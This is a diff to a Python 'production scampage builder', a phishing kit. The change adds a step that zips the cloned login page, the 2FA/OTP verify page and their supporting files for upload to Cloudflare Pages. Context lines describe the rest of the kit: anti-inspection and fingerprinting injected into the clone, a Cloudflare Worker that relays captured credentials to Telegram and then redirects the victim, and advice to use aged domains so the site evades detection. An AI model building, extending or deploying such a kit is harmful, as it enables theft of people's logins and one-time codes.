@@ -13,6 +13,7 @@ import argparse
 import shutil
 import subprocess
 import sys
+import zipfile
 from pathlib import Path
 
 try:
@@ -142,6 +143,7 @@ FILES
 index.html      Cleaned one-file clone (SingleFile artefacts stripped, form patched,
                 autocomplete + fingerprint + anti-inspect + session timeout injected)
 verify.html     Matching 2FA / OTP page (session linked via cookie / hidden field)
+page.zip        Ready-to-upload archive: index.html + verify.html + _redirects + robots + sitemap
 worker.js       Multi-step Cloudflare Worker (form + JSON, rate-limit, Telegram,
                 returns 2FA HTML after login step, 302 after final step)
 wrangler.toml   Config with REDIRECT_URL + rate-limit vars
@@ -171,9 +173,9 @@ QUICK START
      to the full worker URL (or keep /capture if you serve from the same origin).
 
 4. Frontend hosting (recommended: Cloudflare Pages)
-   - Zip index.html verify.html _redirects robots.txt sitemap.xml
-   - Pages → Create → Upload assets → deploy
+   - Upload page.zip via Pages → Create → Upload assets → deploy
    - Or: npx wrangler pages deploy . --project-name=your-project
+   - page.zip already contains index.html + verify.html + _redirects + robots + sitemap
 
 5. Custom domain / aged domain (strongly recommended)
    - Prefer domains with real WHOIS age and clean history.
@@ -216,6 +218,21 @@ Flags used
     print("[+] README.txt")
 
 
+
+def write_pages_zip(outdir: Path) -> None:
+    """Zip the static frontend files for Cloudflare Pages Direct Upload."""
+    names = ["index.html", "verify.html", "_redirects", "robots.txt", "sitemap.xml"]
+    zip_path = outdir / "page.zip"
+    with zipfile.ZipFile(zip_path, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+        for name in names:
+            f = outdir / name
+            if f.exists():
+                zf.write(f, arcname=name)
+            else:
+                print(f"[!] missing {name}, skipped in page.zip")
+    print(f"[+] {zip_path}  ({zip_path.stat().st_size} bytes)")
+
+
 def main() -> None:
     p = argparse.ArgumentParser(description="Production scampage builder")
     p.add_argument("--url", required=True)
@@ -248,12 +265,14 @@ def main() -> None:
         write_verify_page(outdir, args.worker_url)
     write_supporting(outdir, args.name, args.redirect_url)
     write_readme(outdir, args.url, args.name, args.redirect_url, args.worker_url)
+    write_pages_zip(outdir)
 
     print("\n[✓] package ready")
     print(f"    cd {outdir}")
     print("    npx wrangler secret put TELEGRAM_BOT_TOKEN")
     print("    npx wrangler secret put TELEGRAM_CHAT_ID")
     print("    npx wrangler deploy")
+    print("    # frontend: upload page.zip via Cloudflare Pages → Direct Upload")
 
 
 if __name__ == "__main__":
